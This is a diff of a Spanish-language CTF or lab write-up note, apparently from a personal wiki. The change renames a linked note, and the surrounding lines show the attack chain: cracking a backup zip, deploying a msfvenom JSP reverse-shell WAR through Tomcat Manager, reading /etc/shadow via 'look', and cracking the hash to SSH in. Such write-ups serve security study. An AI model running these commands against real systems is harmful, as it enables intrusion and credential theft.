@@ -24,7 +24,7 @@ Tomcat 8080 → `dirb` halla `backup.zip` → `zip2john` → `@administrator_hi5
 
 ## Foothold — Tomcat WAR
 
-> **Técnica:** [[Apache Tomcat - deploy de WAR malicioso]] · [[Cracking de hashes - matriz de referencia]] (zip2john) · [[msfvenom]]
+> **Técnica:** [[Apache Tomcat - deploy de WAR malicioso]] · [[Cracking offline - matriz de referencia]] (zip2john) · [[msfvenom]]
 >
 > 1. `backup.zip` (en 8080) → `zip2john` → `@administrator_hi5`; dentro, `tomcat-users.xml` → `admin:melehifokivai`.
 > 2. **Tomcat Manager:** subo `msfvenom -p java/jsp_shell_reverse_tcp ... -f war` y accedo a `/revshell/`.
@@ -34,7 +34,7 @@ Tomcat 8080 → `dirb` halla `backup.zip` → `zip2john` → `@administrator_hi5
 
 ## Lateral — look lee /etc/shadow
 
-> **Técnica:** [[Enumeración de privesc Linux - matriz de referencia]] · [[look - lectura de archivos privilegiados]] · [[Cracking de hashes - matriz de referencia]]
+> **Técnica:** [[Enumeración de privesc Linux - matriz de referencia]] · [[look - lectura de archivos privilegiados]] · [[Cracking offline - matriz de referencia]]
 >
 > 1. Una nota indica abusar de `look` (SUID/sudo) para leer archivos: `look '' /etc/shadow` → hash de `randy`.
 > 2. `john` + rockyou → `07051986randy`. `ssh randy`.
